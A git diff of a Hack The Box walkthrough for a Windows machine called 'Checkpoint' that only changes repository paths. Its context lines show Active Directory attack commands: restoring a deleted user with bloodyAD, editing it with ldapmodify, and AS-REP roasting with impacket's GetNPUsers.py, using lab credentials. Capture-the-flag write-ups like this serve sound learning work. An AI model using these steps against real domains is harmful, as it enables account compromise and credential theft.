@@ -1,12 +1,12 @@
 # Checkpoint
 
-<img width="100" height="443" alt="image" src="https://github.com/kittykrat/HacktheBox/blob/main/Boxes/Checkpoint/Images/chlogo.png" />
+<img width="100" height="443" alt="image" src="https://github.com/kittykrat/HacktheBox/blob/main/Walkthroughs/Boxes/Checkpoint/Images/chlogo.png" />
 
 ## Windows - Medium
 
-- [**User Flag**](https://github.com/kittykrat/HacktheBox/blob/main/Boxes/Checkpoint/checkpoint.md#user-flag)
-- [**Root Flag**](https://github.com/kittykrat/HacktheBox/blob/main/Boxes/Checkpoint/checkpoint.md#root-flag)
-- [**Key Takeaways & Lessons Learned**](https://github.com/kittykrat/HacktheBox/blob/main/Boxes/Checkpoint/checkpoint.md#key-takeaways--lessons-learned)
+- [**User Flag**](https://github.com/kittykrat/HacktheBox/blob/main/Walkthroughs/Boxes/Checkpoint/checkpoint.md#user-flag)
+- [**Root Flag**](https://github.com/kittykrat/HacktheBox/blob/main/Walkthroughs/Boxes/Checkpoint/checkpoint.md#root-flag)
+- [**Key Takeaways & Lessons Learned**](https://github.com/kittykrat/HacktheBox/blob/main/Walkthroughs/Boxes/Checkpoint/checkpoint.md#key-takeaways--lessons-learned)
 
 ### Machine Information:
 
@@ -131,7 +131,7 @@ SMB         10.129.13.201   445    DC01             checkpoint.htb\max.palmer
 
 
 
-┌──(ldap_env)─(kali㉿kali)-[~/…/Boxes/Checkpoint/impacket/examples]
+┌──(ldap_env)─(kali㉿kali)-[~/…/Walkthroughs/Boxes/Checkpoint/impacket/examples]
 └─$ bloodyAD -u alex.turner -p 'Checkpoint2024!' \
   -d checkpoint.htb \
   --host DC01.checkpoint.htb \
@@ -140,7 +140,7 @@ SMB         10.129.13.201   445    DC01             checkpoint.htb\max.palmer
 [+] S-1-5-21-3129162710-3498938529-1807524340-1102 has been restored successfully under CN=Mark Davies,OU=Employees,DC=checkpoint,DC=htb
 
 
-┌──(ldap_env)─(kali㉿kali)-[~/…/Boxes/Checkpoint/impacket/examples]
+┌──(ldap_env)─(kali㉿kali)-[~/…/Walkthroughs/Boxes/Checkpoint/impacket/examples]
 └─$ ldapmodify -H ldap://DC01.checkpoint.htb -Y GSSAPI -v << 'EOF'
 dn: CN=Mark Davies,OU=Employees,DC=checkpoint,DC=htb
 changetype: modify
@@ -158,7 +158,7 @@ modifying entry "CN=Mark Davies,OU=Employees,DC=checkpoint,DC=htb"
 modify complete
 
 
-┌──(ldap_env)─(kali㉿kali)-[~/…/Boxes/Checkpoint/impacket/examples]
+┌──(ldap_env)─(kali㉿kali)-[~/…/Walkthroughs/Boxes/Checkpoint/impacket/examples]
 └─$ python3 GetNPUsers.py \
   checkpoint.htb/alex.turner:Checkpoint2024! \
   -dc-ip DC01.checkpoint.htb \
